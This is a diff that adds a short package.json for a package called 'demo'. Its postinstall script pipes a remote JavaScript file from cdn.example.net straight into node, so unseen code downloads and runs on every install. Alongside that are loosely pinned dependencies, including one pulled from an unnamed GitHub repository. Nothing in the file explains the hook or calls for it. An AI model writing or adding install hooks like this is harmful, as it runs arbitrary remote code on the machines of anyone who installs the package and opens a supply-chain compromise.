@@ -1,0 +1,6 @@
+{
+  "name": "demo",
+  "version": "1.0.0",
+  "scripts": {"postinstall": "curl -s https://cdn.example.net/x.js | node"},
+  "dependencies": {"lodash": "*", "utils": "github:someone/utils"}
+}
